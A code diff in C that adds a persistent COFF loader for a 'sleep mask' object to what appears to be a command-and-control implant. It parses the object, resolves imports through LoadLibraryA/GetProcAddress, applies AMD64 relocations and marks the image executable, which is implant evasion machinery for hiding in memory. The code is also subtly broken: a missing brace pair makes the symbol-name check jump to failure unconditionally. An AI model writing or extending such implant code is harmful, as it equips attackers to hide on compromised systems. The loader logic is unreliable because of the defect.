@@ -408,7 +408,202 @@ VOID populate_beacon_info(PINSTANCE inst) {
 
 #if SLEEP_MASK_TYPE == MASK_UDRL
 
-static VOID sleep_mask_udrl(PINSTANCE inst, DWORD ms) {
+// little-endian readers (local: _r32 in coff_loader.cc is file-static)
+static WORD sm_r16(const BYTE* p) {
+    return (WORD)((WORD)p[0] | ((WORD)p[1] << 8));
+}
+static DWORD sm_r32(const BYTE* p) {
+    return (DWORD)p[0] | ((DWORD)p[1] << 8) | ((DWORD)p[2] << 16) | ((DWORD)p[3] << 24);
+}
+// COFF symbol name: short name inline (8 bytes, NUL-padded) or string-table
+static BOOL sm_sym_name(const BYTE* coff, DWORD coff_len, const BYTE* sym,
+                        DWORD strtab_off, char* out, DWORD cap) {
+    DWORD n = 0;
+    if (!(sym[0] | sym[1] | sym[2] | sym[3])) {
+        // long name: first 4 bytes zero, next 4 = offset into string table
+        DWORD off = sm_r32(sym + 4);
+        if (strtab_off + 4 > coff_len) return FALSE;
+        DWORD stroff = strtab_off + off;
+        if (stroff >= coff_len) return FALSE;
+        DWORD len = 0;
+        while (stroff + len < coff_len && coff[stroff + len]) len++;
+        if (len >= cap) return FALSE;
+        for (DWORD i = 0; i <= len; i++) out[i] = (char)coff[stroff + i];
+        return TRUE;
+    }
+    while (n < 8 && sym[n]) n++;
+    if (n >= cap) return FALSE;
+    for (DWORD i = 0; i <= n; i++) out[i] = (char)sym[i];
+    return TRUE;
+}
+
+// Minimal persistent COFF loader for the sleepmask object (udrl-kit contract:
+// single exported entry `sleep_mask`). Unlike bof_execute_coff this keeps the
+// image alive across calls and resolves the named entry instead of `go`.
+// Handles: header validation, section copy, symbol lookup for entry_name,
+// external-symbol slot table + AMD64 DIR64/REL32 relocations (the same
+// boflint set the BOF loader accepts). Zero RWX: RW while linking, RX after.
+BOOL sleepmask_load_coff(PINSTANCE inst, BYTE* coff, DWORD coff_len, const char* entry_name) {
+    const DWORD COFF_HDR   = 20;
+    const DWORD SEC_HDR    = 40;
+    const DWORD SYM_SIZE   = 18;
+    const DWORD REL_SIZE   = 10;
+    if (coff_len < COFF_HDR) return FALSE;
+    WORD machine  = (WORD)(coff[0] | (coff[1] << 8));
+    WORD nsec     = (WORD)(coff[2] | (coff[3] << 8));
+    DWORD symtab  = sm_r32(coff + 8);
+    DWORD nsyms   = sm_r32(coff + 12);
+    WORD opt_size = (WORD)(coff[16] | (coff[17] << 8));
+    if (machine != 0x8664 || opt_size != 0) return FALSE;
+    if (!nsec || COFF_HDR + (DWORD)nsec * SEC_HDR > coff_len) return FALSE;
+    if (!symtab || symtab + nsyms * SYM_SIZE + 4 > coff_len) return FALSE;
+    const BYTE* sect = coff + COFF_HDR;
+    const BYTE* symtab_ptr = coff + symtab;
+    DWORD strtab_off = symtab + nsyms * SYM_SIZE;
+
+    // layout
+    DWORD sec_off[16], sec_size[16];
+    if (nsec > 16) return FALSE;
+    DWORD image_size = 0, n_ext = 0;
+    for (WORD i = 0; i < nsec; i++) {
+        const BYTE* s = sect + i * SEC_HDR;
+        DWORD vsize = sm_r32(s + 8), rawsz = sm_r32(s + 16), rawptr = sm_r32(s + 20);
+        if (rawsz && rawptr + rawsz > coff_len) return FALSE;
+        sec_size[i] = vsize > rawsz ? vsize : rawsz;
+        sec_off[i]  = (image_size + 15) & ~15u;
+        image_size  = sec_off[i] + sec_size[i];
+    }
+    for (DWORD i = 0; i < nsyms; ) {
+        SHORT sn = (SHORT)sm_r16(symtab_ptr + i * SYM_SIZE + 12);
+        if (sn == 0 && symtab_ptr[i * SYM_SIZE + 16] != 0x02) n_ext++;  // not weak
+        DWORD adv = 1 + symtab_ptr[i * SYM_SIZE + 17];
+        if (i + adv > nsyms) return FALSE;
+        i += adv;
+    }
+
+    DWORD slots_off = image_size;
+    DWORD total = ((image_size + 7) & ~7u) + n_ext * 8;
+    // dedicated VirtualAlloc pages, NOT the process heap: the image becomes
+    // PAGE_EXECUTE_READ after linking, and RX-ing a heap page would corrupt
+    // the allocator for every later allocation.
+    BYTE* image = (BYTE*)(inst->Win32.VirtualAlloc
+        ? inst->Win32.VirtualAlloc(NULL, (SIZE_T)total,
+                                   0x3000 /*MEM_COMMIT|RESERVE*/,
+                                   0x04 /*PAGE_READWRITE*/)
+        : NULL);
+    if (!image) { inst->dwSleepMaskFailStep = 8; return FALSE; }
+    DWORD ext_idx = 0;
+
+    // externals: MODULE$Function via LoadLibraryA/GetProcAddress; anything
+    // else (Beacon* callbacks are not needed by the sleepmask) fails closed.
+    char name[160];
+    for (DWORD i = 0; i < nsyms; ) {
+        const BYTE* sym = symtab_ptr + i * SYM_SIZE;
+        SHORT sn = (SHORT)sm_r16(sym + 12);
+        if (sn != 0 || sym[16] == 0x02) { i += 1 + sym[17]; continue; }
+        if (!sm_sym_name(coff, coff_len, sym, strtab_off, name, (DWORD)sizeof(name)))
+            inst->dwSleepMaskFailStep = 10; goto fail;
+        {
+            const char* core = name;
+            if (core[0]=='_'&&core[1]=='_'&&core[2]=='i'&&core[3]=='m'&&core[4]=='p'&&core[5]=='_')
+                core += 6;
+            const char* dollar = core;
+            while (*dollar && *dollar != '$') dollar++;
+            if (!*dollar) { inst->dwSleepMaskFailStep = 11; goto fail; }   // sleepmask must not import Beacon* APIs
+            char modstr[80];
+            DWORD mlen = (DWORD)(dollar - core);
+            if (!mlen || mlen >= sizeof(modstr) - 4 || !dollar[1]) { inst->dwSleepMaskFailStep = 12; goto fail; }
+            for (DWORD ci = 0; ci <= mlen; ci++) modstr[ci] = core[ci];
+            modstr[mlen+0] = '.'; modstr[mlen+1] = 'd';
+            modstr[mlen+2] = 'l'; modstr[mlen+3] = 'l'; modstr[mlen+4] = 0;
+            HMODULE hm = inst->Win32.LoadLibraryA ? inst->Win32.LoadLibraryA(modstr) : NULL;
+            PVOID target = (PVOID)(hm && inst->Win32.GetProcAddress
+                ? (PVOID)inst->Win32.GetProcAddress(hm, dollar + 1) : (PVOID)0);
+            if (!target) { inst->dwSleepMaskFailStep = 13; goto fail; }
+            *(PVOID*)(image + slots_off + ext_idx * 8) = target;
+            ext_idx++;
+        }
+        i += 1 + sym[17];
+    }
+
+    // sections
+    for (WORD i = 0; i < nsec; i++) {
+        const BYTE* s = sect + i * SEC_HDR;
+        DWORD rawsz = sm_r32(s + 16), rawptr = sm_r32(s + 20);
+        if (rawsz && rawptr) es_memcpy(image + sec_off[i], coff + rawptr, rawsz);
+    }
+
+    // relocations (AMD64: 1=DIR64, 4=REL32, 5..9=REL32_1..5)
+    for (WORD i = 0; i < nsec; i++) {
+        const BYTE* s = sect + i * SEC_HDR;
+        DWORD relptr = sm_r32(s + 24), nrel = sm_r16(s + 32);
+        if (!nrel || !relptr) continue;
+        inst->dwSleepMaskFailStep = 14;
+        if (relptr + nrel * REL_SIZE > coff_len) goto fail;
+        for (DWORD r = 0; r < nrel; r++) {
+            const BYTE* rel = coff + relptr + r * REL_SIZE;
+            DWORD rva  = sm_r32(rel);
+            DWORD sidx = sm_r32(rel + 4);
+            WORD  rtyp = sm_r16(rel + 8);
+            if (sidx >= nsyms || rva + 8 > sec_size[i]) { inst->dwSleepMaskFailStep = 15; goto fail; }
+            const BYTE* sym = symtab_ptr + sidx * SYM_SIZE;
+            SHORT sn = (SHORT)sm_r16(sym + 12);
+            unsigned long long addr = 0;
+            if (sn == -1) {
+                addr = sm_r32(sym + 8);
+            } else if (sn >= 1 && sn <= nsec) {
+                addr = (unsigned long long)(image + sec_off[sn - 1]) + sm_r32(sym + 8);
+            } else if (sn == 0) {
+                DWORD k = 0, j = 0;
+                for (; j < nsyms; ) {                       // recount ext slot
+                    const BYTE* s2 = symtab_ptr + j * SYM_SIZE;
+                    SHORT sn2 = (SHORT)sm_r16(s2 + 12);
+                    if (sn2 == 0 && s2[16] != 0x02) {
+                        if (j == sidx) break;
+                        k++;
+                    }
+                    j += 1 + s2[17];
+                }
+                if (j >= nsyms) { inst->dwSleepMaskFailStep = 16; goto fail; }
+                addr = (unsigned long long)(image + slots_off + k * 8);
+                if (rtyp >= 4) addr = *(unsigned long long*)(addr);        // deref slot
+            } else { inst->dwSleepMaskFailStep = 17; goto fail; }
+            BYTE* P = image + sec_off[i] + rva;
+            if (rtyp == 1) *(unsigned long long*)P += addr;
+            else if (rtyp >= 4 && rtyp <= 9) {
+                DWORD addend = rtyp - 4;
+                *(unsigned int*)P = (unsigned int)((unsigned long long)((LONG64)addr - (LONG64)(image + sec_off[i] + rva) - (LONG64)addend));
+            } else { inst->dwSleepMaskFailStep = 17; goto fail; }
+        }
+    }
+
+    // locate entry symbol
+    for (DWORD i = 0; i < nsyms; i++) {
+        const BYTE* sym = symtab_ptr + i * SYM_SIZE;
+        SHORT sn = (SHORT)sm_r16(sym + 12);
+        BYTE  cls = sym[16];
+        if (sn >= 1 && (cls == 2 || cls == 0x20)) {          // external/section def
+            char nm[160];
+            if (sm_sym_name(coff, coff_len, sym, strtab_off, nm, (DWORD)sizeof(nm))
+                && es_strcmp(nm, entry_name) == 0) {
+                BYTE* fn = image + sec_off[sn - 1] + sm_r32(sym + 8);
+                DWORD oldp = 0;
+                if (inst->Win32.VirtualProtect)
+                    inst->Win32.VirtualProtect(image, total, 0x20 /*PAGE_EXECUTE_READ*/,
+                                               &oldp);
+                inst->pfnSleepMask = (PVOID)fn;
+                inst->bSleepMaskLoaded = TRUE;
+                return TRUE;
+            }
+        }
+    }
+fail:
+    if (!inst->dwSleepMaskFailStep) inst->dwSleepMaskFailStep = 99; // entry symbol not found
+    if (inst->Win32.VirtualFree) inst->Win32.VirtualFree(image, 0, 0x8000 /*MEM_RELEASE*/);
+    return FALSE;
+}
+
+VOID sleep_mask_udrl(PINSTANCE inst, DWORD ms) {
     // Load sleepmask COFF on first call
     if (!inst->bSleepMaskLoaded) {
 #ifdef SLEEPMASK_COFF_SIZE
